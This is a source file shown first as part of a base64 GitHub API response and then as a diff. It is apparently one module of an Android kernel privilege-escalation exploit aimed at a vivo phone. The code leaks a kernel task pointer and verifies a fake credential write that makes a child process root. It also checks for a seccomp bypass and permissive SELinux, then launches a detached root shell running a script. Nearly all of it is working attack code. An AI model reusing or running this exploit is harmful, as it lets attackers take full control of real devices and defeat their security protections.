CAgcmV0dXJu\nIDA7CiAgICAgICAgfQogICAgICAgIHByX3N1Y2Nlc3MoImZha2UgY3JlZCBs\nYW5kZWQ7IGNoaWxkIHVpZCAldSAtPiAldVxuIiwKICAgICAgICAgICAgICAg\nICAgIHN0YWdlLT5iYXNlbGluZV91aWQsIGNoaWxkX3VpZCk7CiAgICAgICAg\ncmV0dXJuIDE7CiAgICB9CgogICAgaW50MzJfdCB2ZXJpZnlfc2VjY29tcF9w\ncm9iZV9zdGFnZSh2b2lkICpjb250ZXh0KSB7CiAgICAgICAgYXV0byAqc3Rh\nZ2UgPSBzdGF0aWNfY2FzdDxzdHJ1Y3QgdzJfc3RhZ2VfY29udGV4dCAqPihj\nb250ZXh0KTsKICAgICAgICBpZiAod3JpdGUoc3RhZ2UtPnBpcGVzLmNtZF93\ncml0ZS5nZXQoKSwgIkYiLCAxKSAhPSAxKSByZXR1cm4gMDsKCiAgICAgICAg\ndWludDMyX3QgY29kZSA9IDA7CiAgICAgICAgaWYgKHJlYWRfdmVyaWZ5X3Rp\nbWVvdXQoc3RhZ2UtPnBpcGVzLnVpZF9yZWFkLmdldCgpLCAmY29kZSwgc2l6\nZW9mKGNvZGUpKSAhPQogICAgICAgICAgICBzdGF0aWNfY2FzdDxzc2l6ZV90\nPihzaXplb2YoY29kZSkpKSB7CiAgICAgICAgICAgIHByX3dhcm5pbmcoInNl\nY2NvbXAgcHJvYmUgcmVhZCB0aW1lZCBvdXQgKDNzKVxuIik7CiAgICAgICAg\nICAgIHJldHVybiAwOwogICAgICAgIH0KICAgICAgICBwcl9pbmZvKCJzZWNj\nb21wIGZpbml0X21vZHVsZSBwcm9iZSA9IDB4JXhcbiIsIGNvZGUpOwogICAg\nICAgIC8qIFNJR1NZUyAoMHhmZmZmZmZmZCkgPSBmaWx0ZXIga2lsbHM7IEVQ\nRVJNL0VOT1NZUyA9IGl0cyBSRVRfRVJSTk8gYWN0aW9ucy4KICAgICAqIFdp\ndGggaW5pdF9jcmVkICsgcGVybWlzc2l2ZSBTRUxpbnV4IGEgcmVhbCBwcm9i\nZSBmYWlscyB3aXRoIGEgbm9ybWFsCiAgICAgKiBlcnJubyBpbnN0ZWFkLiAq\nLwogICAgICAgIGlmIChjb2RlID09IDB4ZmZmZmZmZmQgfHwgY29kZSA9PSAw\neGZmZmZmZmZlIHx8IGNvZGUgPT0gMHhmZmZmZmZmZiB8fAogICAgICAgICAg\nICBjb2RlID09IDEgfHwgY29kZSA9PSAzOCkgewogICAgICAgICAgICByZXR1\ncm4gMDsKICAgICAgICB9CiAgICAgICAgcHJfc3VjY2VzcygiY2hpbGQgc2Vj\nY29tcCBmaWx0ZXIgYnlwYXNzZWQgKGZpbml0X21vZHVsZSBlcnJubz0ldSlc\nbiIsIGNvZGUpOwogICAgICAgIHJldHVybiAxOwogICAgfQoKICAgIGludDMy\nX3QgdmVyaWZ5X2xlYWZfZGlyX3N0YWdlKHZvaWQgKmNvbnRleHQpIHsKICAg\nICAgICBhdXRvICpzdGFnZSA9IHN0YXRpY19jYXN0PHN0cnVjdCB3M19zdGFn\nZV9jb250ZXh0ICo+KGNvbnRleHQpOwogICAgICAgIGlmICh3cml0ZShzdGFn\nZS0+cGlwZXMuY21kX3dyaXRlLmdldCgpLCAiTSIsIDEpICE9IDEpIHJldHVy\nbiAwOwoKICAgICAgICB1aW50MzJfdCByZXBvcnQgPSAwOwogICAgICAgIGlm\nIChyZWFkX3ZlcmlmeV90aW1lb3V0KHN0YWdlLT5waXBlcy51aWRfcmVhZC5n\nZXQoKSwgJnJlcG9ydCwgc2l6ZW9mKHJlcG9ydCkpICE9CiAgICAgICAgICAg\nIHN0YXRpY19jYXN0PHNzaXplX3Q+KHNpemVvZihyZXBvcnQpKSkgewogICAg\nICAgICAgICBwcl93YXJuaW5nKCJsZWFmIGRpciBwcm9iZSByZWFkIHRpbWVk\nIG91dCAoM3MpXG4iKTsKICAgICAgICAgICAgcmV0dXJuIDA7CiAgICAgICAg\nfQogICAgICAgIHNpemVfdCBsZW4gPSAocmVwb3J0ID4+IDgpICYgMHhmZjsK\nICAgICAgICB1bnNpZ25lZCBjaGFyIGMwID0gc3RhdGljX2Nhc3Q8dW5zaWdu\nZWQgY2hhcj4ocmVwb3J0ICYgMHhmZik7CiAgICAgICAgcHJfaW5mbygibGVh\nZiBkaXIgcHJvYmUgY29tbV9sZW49JXUgY29tbVswXT0lMDJ4XG4iLCAodW5z\naWduZWQpIGxlbiwgYzApOwogICAgICAgIGlmIChsZW4gPT0gOCkgewogICAg\nICAgICAgICBzdGFnZS0+bGVhZl90b190YXJnZXQ4ID0gMTsKICAgICAgICAg\nICAgcHJfaW5mbygibGVhZj0xIHdyaXRlIGxhbmRzIG9uIFt0YXJnZXQrOF1c\nbiIpOwogICAgICAgICAgICByZXR1cm4gMTsKICAgICAgICB9CiAgICAgICAg\naWYgKGxlbiA9PSAwKSB7CiAgICAgICAgICAgIHN0YWdlLT5sZWFmX3RvX3Rh\ncmdldDggPSAwOwogICAgICAgICAgICBwcl9pbmZvKCJsZWFmPTEgd3JpdGUg\nbGFuZHMgb24gW3RhcmdldF1cbiIpOwogICAgICAgICAgICByZXR1cm4gMTsK\nICAgICAgICB9CiAgICAgICAgaWYgKGxlbiA9PSAxNSkgewogICAgICAgICAg\nICBwcl93YXJuaW5nKCJsZWFmIGRpciBwcm9iZTogY29tbSB1bnRvdWNoZWQg\nKHdyaXRlIG1pc3NlZCB0aGUgY29tbSBmaWVsZClcbiIpOwogICAgICAgICAg\nICByZXR1cm4gMDsKICAgICAgICB9CiAgICAgICAgcHJfd2FybmluZygibGVh\nZiBkaXIgcHJvYmUgYW1iaWd1b3VzIChsZW49JXUgYzA9JTAyeClcbiIsICh1\nbnNpZ25lZCkgbGVuLCBjMCk7CiAgICAgICAgcmV0dXJuIDA7CiAgICB9Cn0g\nLy8gbmFtZXNwYWNlIGxzcHJpdmlsZWdlOjpzZXNzaW9uOjp2aWN0aW0K\n","encoding":"base64","_links":{"self":"https://api.github.com/repos/berkedel/ghostlock-app/contents/src/core/session/victim_process.cpp?ref=vivo-iQOO12-I2220","git":"https://api.github.com/repos/berkedel/ghostlock-app/git/blobs/4650fc96d2c029506e66722b4c52d3054afc579e","html":"https://github.com/berkedel/ghostlock-app/blob/vivo-iQOO12-I2220/src/core/session/victim_process.cpp"}}
+/*
+ * LSPrivilege — victim process protocol: spawn, command pipe loop, root handoff.
+ *
+ * Split out of main.cpp; the statement order and log text are unchanged.
+ */
+
+#include "session/victim_process.hpp"
+
+#include "attack/ops.hpp"
+#include "support/native_resource.hpp"
+
+#include <array>
+#include <poll.h>
+
+namespace lsprivilege::session::victim {
+    /* Bounded verify read: a zombified child (vivo vr.ko tagB) leaves the
+     * uid pipe silent forever, and the stock blocking read hangs the run. */
+    static int32_t read_verify_timeout(int fd, void *buf, size_t bytes) {
+        struct pollfd pfd{};
+        pfd.fd = fd;
+        pfd.events = POLLIN;
+        if (poll(&pfd, 1, 3000) <= 0) return -1;
+        return static_cast<int32_t>(read(fd, buf, bytes));
+    }
+    /* rooted exits kfree the static init_cred (w2 stores it with no
+ * get_cred). park forever, oom_score_adj -1000 so lmkd skips us. */
+    static void park_child_process_forever(void) {
+        support::UniqueFd adj(open("/proc/self/oom_score_adj", O_WRONLY | O_CLOEXEC));
+        if (adj.valid()) {
+            const char value[] = "-1000";
+            (void) write(adj.get(), value, sizeof(value) - 1);
+        }
+        for (;;) pause();
+    }
+
+    static void child_main(VictimContext &p) {
+        p.task_read.reset();
+        p.cmd_write.reset();
+        p.uid_read.reset();
+        setpgid(0, 0); /* own group; the parent kills the whole tree on timeout */
+        fcntl(p.uid_write.get(), F_SETFD, FD_CLOEXEC); /* keep the probe pipe out of the
+                                          * root shell / ksud chain */
+        prctl(PR_SET_NAME, "ghostleaf_0123456789");
+        /* a real leak reproduces, a fluke vote winner does not. w2 writes to
+     * this address, so two runs must agree or the leak is discarded. */
+        uintptr_t my_task = attack::perf_find_task();
+        int32_t leak_agreed = 0;
+        for (int32_t i = 0; i < 2 && my_task; i++) {
+            uintptr_t again = attack::perf_find_task();
+            if (again == my_task) {
+                leak_agreed = 1;
+                break;
+            }
+            my_task = again;
+        }
+        if (!leak_agreed) my_task = 0;
+        write(p.task_write.get(), &my_task, sizeof(my_task));
+        p.task_write.reset();
+        if (!my_task) _exit(1);
+        char cmd;
+        while (read(p.cmd_read.get(), &cmd, 1) == 1) {
+            if (cmd == 'C') {
+                uint32_t uid = getuid();
+                write(p.uid_write.get(), &uid, sizeof(uid));
+            } else if (cmd == 'F') {
+                /* Forked finit_module probe after W3 cleared TIF_SECCOMP and
+             * seccomp.mode: mode==2 re-arms TIF_SECCOMP on fork (probe hits the
+             * filter); mode==0 lets it run filter-free to a normal errno. Forked
+             * so SIGSYS costs only this. */
+                uint32_t code = 0xffffffff;
+                int32_t probe_pipe[2];
+                if (pipe(probe_pipe) == 0) {
+                    pid_t probe = fork();
+                    if (probe == 0) {
+                        close(probe_pipe[0]);
+                        /* Forked probe: keep default SIGSYS so the filter kills it. */
+                        signal(SIGSYS, SIG_DFL);
+                        errno = 0;
+                        long r = syscall(__NR_finit_module, 0, 0, 0);
+                        uint32_t out = (r == 0) ? 0 : static_cast<uint32_t>errno;
+                        ssize_t nw = write(probe_pipe[1], &out, sizeof(out));
+                        (void) nw;
+                        _exit(0);
+                    }
+                    close(probe_pipe[1]);
+                    int32_t st = 0;
+                    if (waitpid(probe, &st, 0) == probe && WIFEXITED(st)) {
+                        ssize_t nr = read(probe_pipe[0], &code, sizeof(code));
+                        if (nr != static_cast<ssize_t>(sizeof(code))) code = 0xfffffffe;
+                    } else {
+                        code = 0xfffffffd; /* probe killed by a signal (SIGSYS) */
+                    }
+                    close(probe_pipe[0]);
+                }
+                write(p.uid_write.get(), &code, sizeof(code));
+            } else if (cmd == 'M') {
+                /* Report comm length + first byte to tell which side a leaf=1 write
+             * landed: comm "ghostleaf_012345" zeroed at [target] reads len 0, at
+             * [target+8] len 8, untouched len 15. */
+                std::array < char, 24 > comm{};
+                support::UniqueFd cf(open("/proc/self/comm", O_RDONLY | O_CLOEXEC));
+                if (cf.valid()) {
+                    const ssize_t n = read(cf.get(), comm.data(), comm.size() - 1);
+                    (void) n;
+                }
+                size_t len = strlen(comm.data());
+                while (len > 0 && comm[len - 1] == '\n') {
+                    comm[len - 1] = 0;
+                    len--;
+                }
+                uint32_t report =
+                        (static_cast<uint32_t>(len) << 8) | static_cast<uint32_t>(static_cast<unsigned char>(comm[0]));
+                write(p.uid_write.get(), &report, sizeof(report));
+            } else if (cmd == 'P') {
+                /* w2 rooted this task; park */
+                p.cmd_read.reset();
+                p.uid_write.reset();
+                park_child_process_forever();
+            } else if (cmd == 'G' || cmd == 'X') {
+                pr_info("handoff: root script path=%s\n", (config::runtime_config_snapshot().root_script_path.c_str()));
+                break;
+            }
+        }
+        p.cmd_read.reset();
+        if (getuid() != 0) {
+            p.uid_write.reset();
+            _exit(1);
+        }
+        /* Don't leak app-side fds into the root shell chain: ksud/zygisk
+     * daemons must not keep their write ends open. */
+        /* Every live descriptor above stdio must not leak into the exec chain,
+         * however high the soft limit goes; the old 1024 cutoff missed the
+         * descriptors the spray opens past it. */
+        int32_t fd_limit = 1024;
+        struct rlimit nofile_limit{};
+        if (getrlimit(RLIMIT_NOFILE, &nofile_limit) == 0 &&
+            nofile_limit.rlim_cur != RLIM_INFINITY &&
+            nofile_limit.rlim_cur <= static_cast<rlim_t>(1048576)) {
+            fd_limit = static_cast<int32_t>(nofile_limit.rlim_cur);
+        }
+        for (int32_t fd = 3; fd < fd_limit; fd++) {
+            int32_t fl = fcntl(fd, F_GETFD);
+            if (fl >= 0) fcntl(fd, F_SETFD, fl | FD_CLOEXEC);
+        }
+        /* Pin the path in a stack buffer before fork/exec. The RuntimeConfig path
+     * is now std::string-owned; passing its heap pointer straight into execl()
+     * failed with EFAULT at the kernel boundary even though userspace could
+     * print it, so the exec path must travel in process-stable stack storage. */
+        std::array < char, 320 > script_path{};
+        snprintf(script_path.data(), script_path.size(), "%s",
+                 config::runtime_config_snapshot().root_script_path.c_str());
+        pid_t worker = fork();
+        if (worker == 0) {
+            /* Detach into a brand-new session: the independent root shell owns the
+         * whole chain (ksud late-load + module watch) and must survive the
+         * exploit parent killing this group on timeout. */
+            if (setsid() < 0) _exit(1);
+            errno = 0;
+            support::UniqueFd probe(open(script_path.data(), O_RDONLY | O_CLOEXEC));
+            pr_info("handoff: script open fd=%d errno=%d path=%s\n", probe.get(), errno,
+                    script_path.data());
+            execl("/system/bin/sh", "sh", script_path.data(),
+                  static_cast<char *>(nullptr));
+            pr_warning("execl root script failed path=%s errno=%d\n",
+                       script_path.data(), errno);
+            _exit(1);
+        }
+        pr_info("handoff: root shell worker pid=%d\n", worker);
+        if (worker < 0) {
+            pr_warning("fork() for root shell failed errno=%d; parking rooted child\n", errno);
+            p.uid_write.reset();
+            park_child_process_forever();
+        }
+        /* the worker holds a fresh cred copy; this task holds the raw init_cred */
+        p.uid_write.reset();
+        park_child_process_forever();
+    }
+
+    static pid_t spawn_child(VictimContext &p) {
+        std::array<int32_t, 2> p1{}, p2{}, p3{};
+        if (pipe(p1.data()) < 0 || pipe(p2.data()) < 0 || pipe(p3.data()) < 0) return -1;
+        p.task_read.reset(p1[0]);
+        p.task_write.reset(p1[1]);
+        p.cmd_read.reset(p2[0]);
+        p.cmd_write.reset(p2[1]);
+        p.uid_read.reset(p3[0]);
+        p.uid_write.reset(p3[1]);
+        pid_t child = fork();
+        if (child < 0) return -1;
+        if (child == 0) {
+            child_main(p);
+            _exit(1);
+        }
+        p.task_write.reset();
+        p.cmd_read.reset();
+        p.uid_write.reset();
+        p.set_child(child);
+        return child;
+    }
+
+    /* Fork the victim and read back the task pointer perf leaked. */
+    std::optional<VictimSpawn> spawn_victim(VictimContext &p) {
+        pid_t child = spawn_child(p);
+        if (child < 0) return std::nullopt;
+        uintptr_t task = 0;
+        ssize_t nr = read(p.task_read.get(), &task, sizeof(task));
+        p.task_read.reset();
+        const uintptr_t leaked = (nr == static_cast<ssize_t>(sizeof(task)))
+                                     ? task
+                                     : 0;
+        return VictimSpawn{child, leaked};
+    }
+
+    int32_t verify_selinux_stage(void *context) {
+        (void) context;
+        if (!attack::check_selinux_off()) return 0;
+        pr_success("SELinux permissive\n");
+        return 1;
+    }
+
+    /* One 'C' probe: returns 1 and fills uid when the child answered. */
+    static int32_t probe_child_uid(struct w2_stage_context *stage,
+                                   uint32_t *uid) {
+        if (write(stage->pipes.cmd_write.get(), "C", 1) != 1) return 0;
+        if (read_verify_timeout(stage->pipes.uid_read.get(), uid,
+                                sizeof(*uid)) !=
+            static_cast<ssize_t>(sizeof(*uid))) {
+            pr_warning("child uid read timed out (3s); child silent\n");
+            return 0;
+        }
+        return 1;
+    }
+
+    int32_t verify_w2_stage(void *context) {
+        auto *stage = static_cast<struct w2_stage_context *>(context);
+        uint32_t child_uid = 9999;
+        if (!probe_child_uid(stage, &child_uid)) return 0;
+        pr_info("child uid = %u\n", child_uid);
+        if (child_uid != 0) return 0;
+        pr_success("child is root!\n");
+        return 1;
+    }
+
+    int32_t capture_w2_baseline(void *context) {
+        auto *stage = static_cast<struct w2_stage_context *>(context);
+        uint32_t uid = 0;
+        if (!probe_child_uid(stage, &uid)) return 0;
+        stage->baseline_uid = uid;
+        pr_info("fake cred baseline uid = %u\n", uid);
+        return 1;
+    }
+
+    int32_t verify_w2_landed_stage(void *context) {
+        auto *stage = static_cast<struct w2_stage_context *>(context);
+        uint32_t child_uid = 0;
+        if (!probe_child_uid(stage, &child_uid)) return 0;
+        /* The fake cred is the reclaimed node itself: usage|uid share bytes
+         * with the rb pointer block, so a landed task->cred swap shows up as
+         * a changed (pointer-fragment) uid, not zero. The worker normalizes
+         * ids via setresuid(0,0,0) after fork; commit_creds' BUG_ON forbids
+         * setresuid on the parked child itself. */
+        if (child_uid == stage->baseline_uid) {
+            pr_info("child uid = %u (baseline %u); write missed\n", child_uid,
+                    stage->baseline_uid);
+            return 0;
+        }
+        pr_success("fake cred landed; child uid %u -> %u\n",
+                   stage->baseline_uid, child_uid);
+        return 1;
+    }
+
+    int32_t verify_seccomp_probe_stage(void *context) {
+        auto *stage = static_cast<struct w2_stage_context *>(context);
+        if (write(stage->pipes.cmd_write.get(), "F", 1) != 1) return 0;
+
+        uint32_t code = 0;
+        if (read_verify_timeout(stage->pipes.uid_read.get(), &code, sizeof(code)) !=
+            static_cast<ssize_t>(sizeof(code))) {
+            pr_warning("seccomp probe read timed out (3s)\n");
+            return 0;
+        }
+        pr_info("seccomp finit_module probe = 0x%x\n", code);
+        /* SIGSYS (0xfffffffd) = filter kills; EPERM/ENOSYS = its RET_ERRNO actions.
+     * With init_cred + permissive SELinux a real probe fails with a normal
+     * errno instead. */
+        if (code == 0xfffffffd || code == 0xfffffffe || code == 0xffffffff ||
+            code == 1 || code == 38) {
+            return 0;
+        }
+        pr_success("child seccomp filter bypassed (finit_module errno=%u)\n", code);
+        return 1;
+    }
+
+    int32_t verify_leaf_dir_stage(void *context) {
+        auto *stage = static_cast<struct w3_stage_context *>(context);
+        if (write(stage->pipes.cmd_write.get(), "M", 1) != 1) return 0;
+
+        uint32_t report = 0;
+        if (read_verify_timeout(stage->pipes.uid_read.get(), &report, sizeof(report)) !=
+            static_cast<ssize_t>(sizeof(report))) {
+            pr_warning("leaf dir probe read timed out (3s)\n");
+            return 0;
+        }
+        size_t len = (report >> 8) & 0xff;
+        unsigned char c0 = static_cast<unsigned char>(report & 0xff);
+        pr_info("leaf dir probe comm_len=%u comm[0]=%02x\n", (unsigned) len, c0);
+        if (len == 8) {
+            stage->leaf_to_target8 = 1;
+            pr_info("leaf=1 write lands on [target+8]\n");
+            return 1;
+        }
+        if (len == 0) {
+            stage->leaf_to_target8 = 0;
+            pr_info("leaf=1 write lands on [target]\n");
+            return 1;
+        }
+        if (len == 15) {
+            pr_warning("leaf dir probe: comm untouched (write missed the comm field)\n");
+            return 0;
+        }
+        pr_warning("leaf dir probe ambiguous (len=%u c0=%02x)\n", (unsigned) len, c0);
+        return 0;
+    }
+} // namespace lsprivilege::session::victim
